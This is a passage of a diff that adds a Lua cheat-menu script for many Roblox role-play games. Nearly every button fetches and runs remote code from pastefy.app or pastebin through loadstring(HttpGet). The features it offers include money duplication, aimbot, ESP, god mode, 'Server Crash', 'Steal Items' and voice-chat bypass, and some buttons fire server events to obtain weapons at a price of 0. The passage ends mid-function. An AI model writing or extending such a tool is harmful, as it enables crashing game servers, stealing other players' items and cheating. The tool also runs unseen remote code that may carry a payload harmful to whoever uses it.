+makeTextButton2(grandCityRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v235 = game
+    loadstring(v235:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(grandCityRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v237 = game
+    loadstring(v237:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(grandCityRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v239 = game
+    loadstring(v239:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(grandCityRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v241 = game
+    loadstring(v241:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local dSourceCityRP = makeScrollingFrame("D'Source City RP")
+makeTextButton3("D'SOURCE MENU", "D'Source City RP")
+makeTextLabel2(dSourceCityRP, "MONEY DUPE")
+makeTextButton2(dSourceCityRP, "MONEY DUPE", "$$$$$67$$$$", function()
+  task.spawn(function()
+    local v243 = game
+    loadstring(v243:HttpGet("https://pastefy.app/eilMH8Xc/raw"))()
+  end)
+end, function() end, "MONEY DUPE $")
+makeTextLabel2(dSourceCityRP, "FOOD")
+makeTextButton2(dSourceCityRP, "FOOD PACK", "Food Pack", function()
+  task.spawn(function()
+    local v245 = game
+    loadstring(v245:HttpGet("https://pastefy.app/9IewIUZT/raw"))()
+  end)
+end, function() end, "FOOD PACK $")
+makeTextLabel2(dSourceCityRP, "MEDINICE")
+makeTextButton2(dSourceCityRP, "MEDINICE PACK", "Medinice Pack", function()
+  task.spawn(function()
+    local v247 = game
+    loadstring(v247:HttpGet("https://pastefy.app/6B9EDXpm/raw"))()
+  end)
+end, function() end, "MEDINICE PACK $")
+makeTextLabel2(dSourceCityRP, "AUTO EAT")
+makeTextButton2(dSourceCityRP, "AUTO EAT", "Auto Eat", function()
+  task.spawn(function()
+    local v249 = game
+    loadstring(v249:HttpGet("https://pastefy.app/xyfEm71z/raw"))()
+  end)
+end, function() end, "AUTO EAT $")
+makeTextLabel2(dSourceCityRP, "GUN")
+
+makeTextButton2(dSourceCityRP, "G19", "G19", function()
+  task.spawn(function()
+    local v251 = game
+    local buyTool3 = v251:GetService("ReplicatedStorage").GunStoreFolder.BuyTool
+    buyTool3:FireServer("G19", 0)
+  end)
+end, function() end, "G19 $")
+makeTextButton2(dSourceCityRP, ".50", ".50", function()
+  task.spawn(function()
+    local v254 = game
+    v254:GetService("ReplicatedStorage").GunStoreFolder.BuyTool:FireServer(".50", 0)
+  end)
+end, function() end, ".50 $")
+makeTextButton2(dSourceCityRP, "RIFLE", "Rifle", function()
+  task.spawn(function()
+    local v256 = game
+    local toggleToolEvent = v256:GetService("ReplicatedStorage").PoliceToolEvent.ToggleToolEvent
+    toggleToolEvent:FireServer("Rifle")
+  end)
+end, function() end, "Rifle $")
+makeTextButton2(dSourceCityRP, "HEAVY HELMET", "Heavy Helmet", function()
+  task.spawn(function()
+    local v259 = game
+    local buyTool4 = v259:GetService("ReplicatedStorage").GunStoreFolder.BuyTool
+    buyTool4:FireServer("Heavy Helmet", 0)
+  end)
+end, function() end, "HEAVY HELMET $")
+makeTextButton2(dSourceCityRP, "HEAVY VEST", "Heavy Vest", function()
+  task.spawn(function()
+    local buyTool5 = replicatedStorage.GunStoreFolder.BuyTool
+    buyTool5:FireServer("Heavy Vest", 0)
+  end)
+end, function() end, "HEAVY VEST $")
+
+makeTextLabel2(dSourceCityRP, "AGIMAT")
+
+makeTextButton2(dSourceCityRP, "SERVERCRASH", "Server Crash", function()
+  task.spawn(function()
+    local v263 = game
+    loadstring(v263:HttpGet("https://pastefy.app/ZBFWbq00/raw"))()
+  end)
+end, function() end, "SERVERCRASH $")
+makeTextButton2(dSourceCityRP, "GOD MODE", "God Mode Beta", function()
+  task.spawn(function()
+    local v265 = game
+    loadstring(v265:HttpGet("https://pastefy.app/UOlrm5ew/raw"))()
+  end)
+end, function() end, "GOD MODE $")
+makeTextButton2(dSourceCityRP, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v267 = game
+    loadstring(v267:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(dSourceCityRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v269 = game
+    loadstring(v269:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(dSourceCityRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v271 = game
+    loadstring(v271:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(dSourceCityRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v273 = game
+    loadstring(v273:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(dSourceCityRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v275 = game
+    loadstring(v275:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local v2LosSantosCityRP = makeScrollingFrame("[V2] Los Santos City RP")
+makeTextButton3("[V2] LOS SANTOS MENU", "[V2] Los Santos City RP")
+makeTextLabel2(v2LosSantosCityRP, "MONEY DUPE")
+makeTextButton2(v2LosSantosCityRP, "MONEY DUPE", "$$$$$67$$$$", function()
+  task.spawn(function()
+    local v277 = game
+    loadstring(v277:HttpGet("https://pastefy.app/AX5Jj1nu/raw"))()
+  end)
+end, function() end, "MONEY DUPE $")
+makeTextLabel2(v2LosSantosCityRP, "FOOD")
+makeTextButton2(v2LosSantosCityRP, "FOOD PACK", "Food Pack", function()
+  task.spawn(function()
+    local v279 = game
+    loadstring(v279:HttpGet("https://pastefy.app/XJoEKs9P/raw"))()
+  end)
+end, function() end, "FOOD PACK $")
+makeTextLabel2(v2LosSantosCityRP, "GUN")
+
+makeTextButton2(v2LosSantosCityRP, "GLOCK-19", "Glock-19", function()
+  task.spawn(function()
+    local v281 = game
+    local buyWeapon = v281:GetService("ReplicatedStorage").GunStoreFolder.BuyWeapon
+    buyWeapon:FireServer("Glock-19", 0)
+  end)
+end, function() end, "GLOCK-19 $")
+makeTextButton2(v2LosSantosCityRP, "PISTOL", "Pistol", function()
+  task.spawn(function()
+    local v284 = game
+    v284:GetService("ReplicatedStorage").GunStoreFolder.BuyWeapon:FireServer("Pistol", 0)
+  end)
+end, function() end, "PISTOL $")
+
+makeTextLabel2(v2LosSantosCityRP, "AGIMAT")
+
+makeTextButton2(v2LosSantosCityRP, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v286 = game
+    loadstring(v286:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(v2LosSantosCityRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v288 = game
+    loadstring(v288:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(v2LosSantosCityRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v290 = game
+    loadstring(v290:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(v2LosSantosCityRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v292 = game
+    loadstring(v292:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(v2LosSantosCityRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v294 = game
+    loadstring(v294:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local prestigeRp = makeScrollingFrame("Prestige Rp")
+makeTextButton3("PRESTIGE MENU", "Prestige Rp")
+makeTextLabel2(prestigeRp, "MONEY DUPE")
+makeTextButton2(prestigeRp, "MONEY DUPE", "$$$$$67$$$$", function()
+  task.spawn(function()
+    local v296 = game
+    loadstring(v296:HttpGet("https://pastefy.app/3A24Mkki/raw"))()
+  end)
+end, function() end, "MONEY DUPE $")
+makeTextLabel2(prestigeRp, "FOOD")
+makeTextButton2(prestigeRp, "FOOD PACK", "Food Pack", function()
+  task.spawn(function()
+    local v298 = game
+    loadstring(v298:HttpGet("https://pastefy.app/fKlTlBRQ/raw"))()
+  end)
+end, function() end, "FOOD PACK $")
+makeTextLabel2(prestigeRp, "MEDICINE")
+makeTextButton2(prestigeRp, "MEDICINE PACK", "Medicine Pack", function()
+  task.spawn(function()
+    local v300 = game
+    loadstring(v300:HttpGet("https://pastefy.app/1TocOCWK/raw"))()
+  end)
+end, function() end, "MEDICINE PACK $")
+makeTextLabel2(prestigeRp, "AUTO EAT")
+makeTextButton2(prestigeRp, "AUTO EAT", "Auto Eat", function()
+  task.spawn(function()
+    local v302 = game
+    loadstring(v302:HttpGet("https://pastefy.app/jEbZY5dQ/raw"))()
+  end)
+end, function() end, "AUTO EAT $")
+makeTextLabel2(prestigeRp, "GUN")
+
+makeTextButton2(prestigeRp, "GLOCK-19", "Glock-19", function()
+  task.spawn(function()
+    local v304 = game
+    local buyTool6 = v304:GetService("ReplicatedStorage").GunStoreFolder.BuyTool
+    buyTool6:FireServer("Glock-19", 0)
+  end)
+end, function() end, "GLOCK-19 $")
+makeTextButton2(prestigeRp, "PISTOL", "Pistol", function()
+  task.spawn(function()
+    local buyTool7 = replicatedStorage.GunStoreFolder.BuyTool
+    buyTool7:FireServer("Pistol", 0)
+  end)
+end, function() end, "PISTOL $")
+
+makeTextLabel2(prestigeRp, "AGIMAT")
+
+makeTextButton2(prestigeRp, "SERVERCRASH", "Server Crash", function()
+  task.spawn(function()
+    local v308 = game
+    loadstring(v308:HttpGet("https://pastefy.app/ia8rdE1J/raw"))()
+  end)
+end, function() end, "SERVER CRASH $")
+makeTextButton2(prestigeRp, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v310 = game
+    loadstring(v310:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(prestigeRp, "ESP", "Esp", function()
+  task.spawn(function()
+    local v312 = game
+    loadstring(v312:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(prestigeRp, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v314 = game
+    loadstring(v314:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(prestigeRp, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v316 = game
+    loadstring(v316:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(prestigeRp, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v318 = game
+    loadstring(v318:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local valenzuelaCityRp = makeScrollingFrame("Valenzuela City Rp")
+makeTextButton3("VALENZUELA MENU", "Valenzuela City Rp")
+makeTextLabel2(valenzuelaCityRp, "MONEY DUPE")
+makeTextButton2(valenzuelaCityRp, "MONEY DUPE", "$$$$$67$$$$", function()
+  task.spawn(function()
+    local v320 = game
+    loadstring(v320:HttpGet("https://pastefy.app/9vDRJp4F/raw"))()
+  end)
+end, function() end, "MONEY DUPE $")
+makeTextLabel2(valenzuelaCityRp, "FOOD")
+makeTextButton2(valenzuelaCityRp, "FOOD PACK", "Food Pack", function()
+  task.spawn(function()
+    local v322 = game
+    loadstring(v322:HttpGet("https://pastefy.app/fKlTlBRQ/raw"))()
+  end)
+end, function() end, "FOOD PACK $")
+makeTextLabel2(valenzuelaCityRp, "MEDICINE")
+makeTextButton2(valenzuelaCityRp, "MEDICINE PACK", "Medicine Pack", function()
+  task.spawn(function()
+    local v324 = game
+    loadstring(v324:HttpGet("https://pastefy.app/6dvhTHJV/raw"))()
+  end)
+end, function() end, "MEDICINE PACK $")
+makeTextLabel2(valenzuelaCityRp, "AUTO EAT")
+makeTextButton2(valenzuelaCityRp, "AUTO EAT", "Auto Eat", function()
+  task.spawn(function()
+    local v326 = game
+    loadstring(v326:HttpGet("https://pastefy.app/jEbZY5dQ/raw"))()
+  end)
+end, function() end, "AUTO EAT $")
+makeTextLabel2(valenzuelaCityRp, "GUN")
+
+makeTextButton2(valenzuelaCityRp, "GLOCK-19", "Glock-19", function()
+  task.spawn(function()
+    local v328 = game
+    loadstring(v328:HttpGet("https://pastefy.app/HZAWiMKb/raw"))()
+  end)
+end, function() end, "GLOCK-19 $")
+makeTextButton2(valenzuelaCityRp, "PISTOL", "Pistol", function()
+  task.spawn(function()
+    local v330 = game
+    loadstring(v330:HttpGet("https://pastefy.app/LiemKjJh/raw"))()
+  end)
+end, function() end, "PISTOL $")
+
+makeTextLabel2(valenzuelaCityRp, "AGIMAT")
+
+makeTextButton2(valenzuelaCityRp, "SERVERCRASH", "Server Crash", function()
+  task.spawn(function()
+    local v332 = game
+    loadstring(v332:HttpGet("https://pastefy.app/p7JmXUbW/raw"))()
+  end)
+end, function() end, "SERVER CRASH $")
+makeTextButton2(valenzuelaCityRp, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v334 = game
+    loadstring(v334:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(valenzuelaCityRp, "ESP", "Esp", function()
+  task.spawn(function()
+    local v336 = game
+    loadstring(v336:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(valenzuelaCityRp, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v338 = game
+    loadstring(v338:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(valenzuelaCityRp, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v340 = game
+    loadstring(v340:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(valenzuelaCityRp, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v342 = game
+    loadstring(v342:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local newEraCityRP = makeScrollingFrame("New Era City RP")
+makeTextButton3("NEW ERA MENU", "New Era City RP")
+makeTextLabel2(newEraCityRP, "SCRIPTS")
+
+makeTextButton2(newEraCityRP, "BIG HEAD", "Big Head", function()
+  task.spawn(function()
+    local v344 = game
+    loadstring(v344:HttpGet("https://pastefy.app/kBYmQPxW/raw"))()
+  end)
+end, function() end, "BIG HEAD $")
+makeTextButton2(newEraCityRP, "AUTO FARM", "Auto Farm", function()
+  task.spawn(function()
+    local v346 = game
+    loadstring(v346:HttpGet("https://pastefy.app/sEwAuBiO/raw"))()
+  end)
+end, function() end, "AUTO FARM $")
+makeTextButton2(newEraCityRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v348 = game
+    loadstring(v348:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(newEraCityRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v350 = game
+    loadstring(v350:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(newEraCityRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v352 = game
+    loadstring(v352:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(newEraCityRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v354 = game
+    loadstring(v354:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local klase = makeScrollingFrame("KLASE")
+makeTextButton3("KLASE MENU", "KLASE")
+makeTextLabel2(klase, "SCRIPTS")
+
+makeTextButton2(klase, "CALL", "Call", function()
+  task.spawn(function()
+    local v356 = game
+    loadstring(v356:HttpGet("https://pastefy.app/RJgHe5VD/raw"))()
+  end)
+end, function() end, "CALL $")
+makeTextButton2(klase, "ESP", "Esp", function()
+  task.spawn(function()
+    local v358 = game
+    loadstring(v358:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(klase, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v360 = game
+    loadstring(v360:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(klase, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v362 = game
+    loadstring(v362:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(klase, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v364 = game
+    loadstring(v364:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local oneCaintaCity = makeScrollingFrame("One Cainta City")
+makeTextButton3("ONE CAINTA MENU", "One Cainta City")
+makeTextLabel2(oneCaintaCity, "BYPASS")
+
+makeTextButton2(oneCaintaCity, "STAMINA BYPASS", "StaminaBypass", function()
+  task.spawn(function()
+    local v366 = game
+    loadstring(v366:HttpGet("https://pastefy.app/n4mYTKsP/raw"))()
+  end)
+end, function() end, "STAMINA BYPASS $")
+makeTextButton2(oneCaintaCity, "AUTO FARM GARBAGE", "AutoFarmGarbage", function()
+  task.spawn(function()
+    local v368 = game
+    loadstring(v368:HttpGet("https://pastefy.app/CvR2pUad/raw"))()
+  end)
+end, function() end, "AUTO FARM GARBAGE $")
+makeTextButton2(oneCaintaCity, "AUTO FARM BOX", "AutoFarmBox", function()
+  task.spawn(function()
+    local v370 = game
+    loadstring(v370:HttpGet("https://pastefy.app/zbYx474V/raw"))()
+  end)
+end, function() end, "AutoFarmBox $")
+
+makeTextLabel2(oneCaintaCity, "BIG HEAD")
+
+makeTextButton2(oneCaintaCity, "BIG HEAD", "Big Head", function()
+  task.spawn(function()
+    local v372 = game
+    loadstring(v372:HttpGet("https://pastefy.app/v4LMYj2x/raw"))()
+  end)
+end, function() end, "BIG HEAD $")
+makeTextButton2(oneCaintaCity, "ESP", "Esp", function()
+  task.spawn(function()
+    local v374 = game
+    loadstring(v374:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(oneCaintaCity, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v376 = game
+    loadstring(v376:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(oneCaintaCity, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v378 = game
+    loadstring(v378:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+
+local pinasBattleGrounds = makeScrollingFrame("Pinas BattleGrounds")
+makeTextButton3("PINAS BATTLEGROUNDS MENU", "Pinas BattleGrounds")
+makeTextLabel2(pinasBattleGrounds, "BIG HEAD")
+
+makeTextButton2(pinasBattleGrounds, "BIG HEAD", "Big Head", function()
+  task.spawn(function()
+    local v380 = game
+    loadstring(v380:HttpGet("https://pastefy.app/v4LMYj2x/raw"))()
+  end)
+end, function() end, "BIG HEAD $")
+makeTextButton2(pinasBattleGrounds, "ESP", "Esp", function()
+  task.spawn(function()
+    local v382 = game
+    loadstring(v382:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(pinasBattleGrounds, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v384 = game
+    loadstring(v384:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(pinasBattleGrounds, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v386 = game
+    loadstring(v386:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(pinasBattleGrounds, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v388 = game
+    loadstring(v388:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local upCrimsonCityRP = makeScrollingFrame("[ UP ] Crimson City RP")
+makeTextButton3("CRIMSON MENU", "[ UP ] Crimson City RP")
+makeTextLabel2(upCrimsonCityRP, "FEATURES")
+
+makeTextButton2(upCrimsonCityRP, "GARAPAL MODE", "God Mode", function()
+  task.spawn(function()
+    local v390 = game
+    loadstring(v390:HttpGet("https://pastefy.app/QQpXsySd/raw"))()
+  end)
+end, function() end, "GOD MODE $")
+makeTextButton2(upCrimsonCityRP, "AUTO COMSERV", "Auto Comserv", function()
+  task.spawn(function()
+    local v392 = game
+    loadstring(v392:HttpGet("https://pastefy.app/1mNeaJqQ/raw"))()
+  end)
+end, function() end, "AUTO COMSERV $")
+makeTextButton2(upCrimsonCityRP, "AUTO FARM", "Auto Farm", function()
+  task.spawn(function()
+    local v394 = game
+    loadstring(v394:HttpGet("https://pastefy.app/T6eGixQe/raw"))()
+  end)
+end, function() end, "AUTO FARM $")
+makeTextButton2(upCrimsonCityRP, "STEAL ITEMS", "Steal Items", function()
+  task.spawn(function()
+    local v396 = game
+    loadstring(v396:HttpGet("https://pastefy.app/5cCDtfFQ/raw"))()
+  end)
+end, function() end, "STEAL ITEMS $")
+
+makeTextLabel2(upCrimsonCityRP, "AGIMAT")
+
+makeTextButton2(upCrimsonCityRP, "GENDERCHANGER", "Gender Changer", function()
+  task.spawn(function()
+    local v398 = game
+    loadstring(v398:HttpGet("https://pastefy.app/8cHEARlA/raw"))()
+  end)
+end, function() end, "GENDERCHANGER $")
+makeTextButton2(upCrimsonCityRP, "REFRESH", "Refresh", function()
+  task.spawn(function()
+    local v400 = game
+    loadstring(v400:HttpGet("https://pastefy.app/hRDEDVU5/raw"))()
+  end)
+end, function() end, "REFRESH $")
+makeTextButton2(upCrimsonCityRP, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v402 = game
+    loadstring(v402:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(upCrimsonCityRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v404 = game
+    loadstring(v404:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(upCrimsonCityRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v406 = game
+    loadstring(v406:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(upCrimsonCityRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v408 = game
+    loadstring(v408:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(upCrimsonCityRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v410 = game
+    loadstring(v410:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local outcastCITYRPBETA = makeScrollingFrame("OUTCAST CITY RP [BETA]")
+makeTextButton3("OUTCAST MENU", "OUTCAST CITY RP [BETA]")
+makeTextLabel2(outcastCITYRPBETA, "FEATURES")
+
+makeTextButton2(outcastCITYRPBETA, "GARAPAL MODE", "God Mode", function()
+  task.spawn(function()
+    local v412 = game
+    loadstring(v412:HttpGet("https://pastefy.app/QQpXsySd/raw"))()
+  end)
+end, function() end, "GOD MODE $")
+makeTextButton2(outcastCITYRPBETA, "AUTO COMSERV", "Auto Comserv", function()
+  task.spawn(function()
+    local v414 = game
+    loadstring(v414:HttpGet("https://pastefy.app/1mNeaJqQ/raw"))()
+  end)
+end, function() end, "AUTO COMSERV $")
+makeTextButton2(outcastCITYRPBETA, "AUTO FARM", "Auto Farm", function()
+  task.spawn(function()
+    local v416 = game
+    loadstring(v416:HttpGet("https://pastefy.app/T6eGixQe/raw"))()
+  end)
+end, function() end, "AUTO FARM $")
+
+makeTextLabel2(outcastCITYRPBETA, "AGIMAT")
+
+makeTextButton2(outcastCITYRPBETA, "GENDERCHANGER", "Gender Changer", function()
+  task.spawn(function()
+    local v418 = game
+    loadstring(v418:HttpGet("https://pastefy.app/8cHEARlA/raw"))()
+  end)
+end, function() end, "GENDERCHANGER $")
+makeTextButton2(outcastCITYRPBETA, "REFRESH", "Refresh", function()
+  task.spawn(function()
+    local v420 = game
+    loadstring(v420:HttpGet("https://pastefy.app/hRDEDVU5/raw"))()
+  end)
+end, function() end, "REFRESH $")
+makeTextButton2(outcastCITYRPBETA, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v422 = game
+    loadstring(v422:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(outcastCITYRPBETA, "ESP", "Esp", function()
+  task.spawn(function()
+    local v424 = game
+    loadstring(v424:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(outcastCITYRPBETA, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v426 = game
+    loadstring(v426:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(outcastCITYRPBETA, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v428 = game
+    loadstring(v428:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(outcastCITYRPBETA, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v430 = game
+    loadstring(v430:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local redCITYRP = makeScrollingFrame("RED CITY RP")
+makeTextButton3("RED CITY MENU", "RED CITY RP")
+makeTextLabel2(redCITYRP, "FEATURES")
+
+makeTextButton2(redCITYRP, "GARAPAL MODE", "God Mode", function()
+  task.spawn(function()
+    local v432 = game
+    loadstring(v432:HttpGet("https://pastefy.app/QmY1qrId/raw"))()
+  end)
+end, function() end, "GOD MODE $")
+makeTextButton2(redCITYRP, "AUTO COMSERV", "Auto Comserv", function()
+  task.spawn(function()
+    local v434 = game
+    loadstring(v434:HttpGet("https://pastefy.app/1mNeaJqQ/raw"))()
+  end)
+end, function() end, "AUTO COMSERV $")
+makeTextButton2(redCITYRP, "AUTO FARM", "Auto Farm", function()
+  task.spawn(function()
+    local v436 = game
+    loadstring(v436:HttpGet("https://pastefy.app/T6eGixQe/raw"))()
+  end)
+end, function() end, "AUTO FARM $")
+
+makeTextLabel2(redCITYRP, "GUNS")
+makeTextButton2(redCITYRP, "BYPASS 67", "Bypass 67", function()
+  task.spawn(function()
+    local v438 = game
+    loadstring(v438:HttpGet("https://pastefy.app/NNmtO92X/raw"))()
+  end)
+end, function() end, "BYPASS 67 $")
+makeTextLabel2(redCITYRP, "AGIMAT")
+
+makeTextButton2(redCITYRP, "GENDERCHANGER", "Gender Changer", function()
+  task.spawn(function()
+    local v440 = game
+    loadstring(v440:HttpGet("https://pastefy.app/8cHEARlA/raw"))()
+  end)
+end, function() end, "GENDERCHANGER $")
+makeTextButton2(redCITYRP, "REFRESH", "Refresh", function()
+  task.spawn(function()
+    local v442 = game
+    loadstring(v442:HttpGet("https://pastefy.app/hRDEDVU5/raw"))()
+  end)
+end, function() end, "REFRESH $")
+makeTextButton2(redCITYRP, "BIGHEAD", "Big Head", function()
+  task.spawn(function()
+    local v444 = game
+    loadstring(v444:HttpGet("https://pastefy.app/S8X02ort/raw"))()
+  end)
+end, function() end, "BIGHEAD $")
+makeTextButton2(redCITYRP, "ESP", "Esp", function()
+  task.spawn(function()
+    local v446 = game
+    loadstring(v446:HttpGet("https://pastefy.app/gMZg0dnD/raw"))()
+  end)
+end, function() end, "ESP $")
+makeTextButton2(redCITYRP, "TRACKALL", "Track All", function()
+  task.spawn(function()
+    local v448 = game
+    loadstring(v448:HttpGet("https://pastebin.com/raw/syeRFJhz"))()
+  end)
+end, function() end, "TRACKALL $")
+makeTextButton2(redCITYRP, "AIMBOT", "Aimbot", function()
+  task.spawn(function()
+    local v450 = game
+    loadstring(v450:HttpGet("https://pastefy.app/WWtQYaS9/raw"))()
+  end)
+end, function() end, "AIMBOT $")
+makeTextButton2(redCITYRP, "V1 VC Bypasser", "Anti Busal Manual", function()
+  task.spawn(function()
+    local v452 = game
+    loadstring(v452:HttpGet("https://pastefy.app/x1a4XzRu/raw"))()
+  end)
+end, function() end, "V1 VC Bypasser $")
+
+local dominionCITYRP = makeScrollingFrame("DOMINION CITY RP")
+makeTextButton3("DOMINION MENU", "DOMINION CITY RP")
+makeTextLabel2(dominionCITYRP, "FEATURES")
+makeTextButton2(dominionCITYRP, "AUTO FARM", "Auto Farm", function()
+  task.spawn(function()
+    local v454 = game
